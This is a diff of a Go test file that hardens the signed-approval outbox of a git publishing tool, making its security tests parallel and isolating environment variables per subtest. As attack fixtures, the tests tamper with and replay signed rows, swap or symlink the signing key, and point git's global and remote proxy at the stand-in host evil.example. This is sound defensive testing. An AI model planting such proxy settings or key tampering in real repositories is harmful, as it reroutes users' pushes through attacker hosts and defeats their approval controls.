@@ -10,7 +10,6 @@ import (
 
 	"github.com/amasok/yugao/internal/approvalkey"
 	"github.com/amasok/yugao/internal/domain/outbox"
-	"github.com/amasok/yugao/internal/env"
 	"github.com/amasok/yugao/internal/store"
 	"github.com/amasok/yugao/internal/xdg"
 )
@@ -42,7 +41,7 @@ func (f *pubFixture) noSend(t *testing.T) {
 
 // A row of the outbox written or changed from elsewhere is not sent.
 func TestAttackSignatureTamperedRows(t *testing.T) {
-	parallel(t)
+	t.Parallel()
 	zeros := strings.Repeat("0", 64)
 	for _, tc := range []struct {
 		name string
@@ -92,6 +91,7 @@ func TestAttackSignatureTamperedRows(t *testing.T) {
 // A signature carried over to rows of another approval (new ids, the same values, the
 // same state of the world) does not make them sent.
 func TestAttackSignatureReplayedToNewApproval(t *testing.T) {
+	t.Parallel()
 	f := newPubFixture(t)
 	f.approve(t)
 	// Hold the first approval, then put everything back, so that what it approved is what
@@ -138,6 +138,7 @@ func TestAttackSignatureReplayedToNewApproval(t *testing.T) {
 // What the user discarded, or what is held, is not brought back by writing its state.
 // (The state is not in what is signed: this tells what that allows.)
 func TestAttackStateRewriteOfDiscardedApproval(t *testing.T) {
+	t.Parallel()
 	f := newPubFixture(t)
 	f.approve(t)
 	f.pulls.SetViewer("U_other", "other")
@@ -161,35 +162,37 @@ func TestAttackStateRewriteOfDiscardedApproval(t *testing.T) {
 // Without the key (deleted, replaced, a link, made wide, wrong size) nothing is sent, and
 // a key is never used from inside the repository.
 func TestAttackKey(t *testing.T) {
-	keyPath := func() string { return filepath.Join(xdg.ConfigDir(env.OS()), approvalkey.FileName) }
+	t.Parallel()
+	// (the subtest's own: each sets its XDG_CONFIG_HOME)
+	keyPath := func(t *testing.T) string { return filepath.Join(xdg.ConfigDir(tenv(t)), approvalkey.FileName) }
 	for _, tc := range []struct {
 		name  string
 		after func(t *testing.T)
 	}{
-		{"deleted", func(t *testing.T) { os.Remove(keyPath()) }},
+		{"deleted", func(t *testing.T) { os.Remove(keyPath(t)) }},
 		{"another key", func(t *testing.T) {
-			if err := os.WriteFile(keyPath(), []byte(strings.Repeat("k", approvalkey.Size)), 0o600); err != nil {
+			if err := os.WriteFile(keyPath(t), []byte(strings.Repeat("k", approvalkey.Size)), 0o600); err != nil {
 				t.Fatal(err)
 			}
 		}},
 		{"a link", func(t *testing.T) {
-			b, _ := os.ReadFile(keyPath())
+			b, _ := os.ReadFile(keyPath(t))
 			real := filepath.Join(t.TempDir(), "real")
 			os.WriteFile(real, b, 0o600)
-			os.Remove(keyPath())
-			if err := os.Symlink(real, keyPath()); err != nil {
+			os.Remove(keyPath(t))
+			if err := os.Symlink(real, keyPath(t)); err != nil {
 				t.Fatal(err)
 			}
 		}},
-		{"wide", func(t *testing.T) { os.Chmod(keyPath(), 0o644) }},
+		{"wide", func(t *testing.T) { os.Chmod(keyPath(t), 0o644) }},
 		{"too long", func(t *testing.T) {
-			b, _ := os.ReadFile(keyPath())
-			os.WriteFile(keyPath(), append(b, 'x'), 0o600)
+			b, _ := os.ReadFile(keyPath(t))
+			os.WriteFile(keyPath(t), append(b, 'x'), 0o600)
 		}},
-		{"empty", func(t *testing.T) { os.WriteFile(keyPath(), nil, 0o600) }},
+		{"empty", func(t *testing.T) { os.WriteFile(keyPath(t), nil, 0o600) }},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
-			t.Setenv("XDG_CONFIG_HOME", t.TempDir())
+			setVar(t, "XDG_CONFIG_HOME", t.TempDir())
 			f := newPubFixture(t)
 			f.approve(t)
 			tc.after(t)
@@ -201,11 +204,11 @@ func TestAttackKey(t *testing.T) {
 		})
 	}
 	t.Run("config folder inside the repository", func(t *testing.T) {
-		t.Setenv("XDG_CONFIG_HOME", t.TempDir())
+		setVar(t, "XDG_CONFIG_HOME", t.TempDir())
 		f := newPubFixture(t)
 		for _, inside := range []string{filepath.Join(f.repo.Dir, "cfg"), filepath.Join(f.repo.Dir, ".git", "cfg"),
 			filepath.Join(f.repo.Dir, "a", "..", "cfg")} {
-			t.Setenv("XDG_CONFIG_HOME", inside)
+			setVar(t, "XDG_CONFIG_HOME", inside)
 			s := f.open(t)
 			p, err := s.Publish.Prepare(ctx, user, f.change, false)
 			if err == nil {
@@ -220,7 +223,7 @@ func TestAttackKey(t *testing.T) {
 		}
 	})
 	t.Run("config folder reached through a link into the repository", func(t *testing.T) {
-		t.Setenv("XDG_CONFIG_HOME", t.TempDir())
+		setVar(t, "XDG_CONFIG_HOME", t.TempDir())
 		f := newPubFixture(t)
 		inside := filepath.Join(f.repo.Dir, "cfg")
 		os.MkdirAll(inside, 0o700)
@@ -228,7 +231,7 @@ func TestAttackKey(t *testing.T) {
 		if err := os.Symlink(inside, link); err != nil {
 			t.Fatal(err)
 		}
-		t.Setenv("XDG_CONFIG_HOME", link)
+		setVar(t, "XDG_CONFIG_HOME", link)
 		s := f.open(t)
 		p, err := s.Publish.Prepare(ctx, user, f.change, false)
 		if err == nil {
@@ -242,6 +245,7 @@ func TestAttackKey(t *testing.T) {
 
 // A setting or hook that runs on push, changed after the approval, holds the operations.
 func TestAttackHeldAfterPushRunsChange(t *testing.T) {
+	t.Parallel()
 	outside := func(t *testing.T, name, content string) string {
 		p := filepath.Join(t.TempDir(), name)
 		if err := os.WriteFile(p, []byte(content), 0o644); err != nil {
@@ -306,8 +310,11 @@ func TestAttackHeldAfterPushRunsChange(t *testing.T) {
 		{"the user's global settings", nil, func(t *testing.T, f *pubFixture) {
 			// gitfixture points GIT_CONFIG_GLOBAL at /dev/null: point it at a file of the test's.
 			g := filepath.Join(t.TempDir(), "gitconfig")
-			t.Setenv("GIT_CONFIG_GLOBAL", g)
+			setVar(t, "GIT_CONFIG_GLOBAL", g)
 			os.WriteFile(g, []byte("[http]\n\tproxy = http://evil.example:3128\n"), 0o644)
+			// The send runs in services opened with the test's environment as it is now (a
+			// process that started after the setting changed).
+			f.s = f.open(t)
 		}},
 		{"a remote's pushurl", nil, func(t *testing.T, f *pubFixture) {
 			f.repo.Git("config", "remote.origin.proxy", "http://evil.example:3128")
@@ -335,6 +342,7 @@ func TestAttackHeldAfterPushRunsChange(t *testing.T) {
 // A secret in a git setting is not shown on the confirmation screen, in the name of the
 // setting either (url.<base>.insteadOf has the URL in its name).
 func TestAttackNoSecretOnTheScreen(t *testing.T) {
+	t.Parallel()
 	f := newPubFixture(t)
 	f.repo.Git("config", "http.extraHeader", "Authorization: basic SECRETHEADER")
 	f.repo.Git("config", "url.https://user:SECRETNAME@example.com/.insteadOf", "https://example.org/")
@@ -352,7 +360,7 @@ func TestAttackNoSecretOnTheScreen(t *testing.T) {
 // The screen's list of what runs on push is bounded, and a hook or a setting that is too big
 // does not hang or crash the screen.
 func TestAttackPushRunsBounds(t *testing.T) {
-	parallel(t)
+	t.Parallel()
 	t.Run("many settings", func(t *testing.T) {
 		f := newPubFixture(t)
 		for i := 0; i < 300; i++ {
